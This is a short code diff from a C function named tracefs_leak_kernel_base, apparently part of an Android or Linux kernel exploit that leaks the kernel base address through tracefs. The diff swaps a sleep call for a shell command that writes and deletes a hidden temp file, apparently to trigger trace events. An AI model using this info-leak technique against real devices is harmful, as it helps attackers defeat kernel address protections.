@@ -20,7 +20,7 @@ int tracefs_leak_kernel_base(uint64_t *out) {
   if (!tracefs_write_str("/sys/kernel/tracing/tracing_on", "1")) return 0;
   int tfd = open("/sys/kernel/tracing/trace", O_WRONLY | O_TRUNC | O_CLOEXEC);
   if (tfd >= 0) close(tfd);
-  system("sleep 0.2 & wait");
+  system("sync; dd if=/dev/zero of=/data/local/tmp/.t bs=4k count=256 conv=fsync 2>/dev/null; rm -f /data/local/tmp/.t");
   sleep(1);
   tracefs_write_str("/sys/kernel/tracing/tracing_on", "0");
 
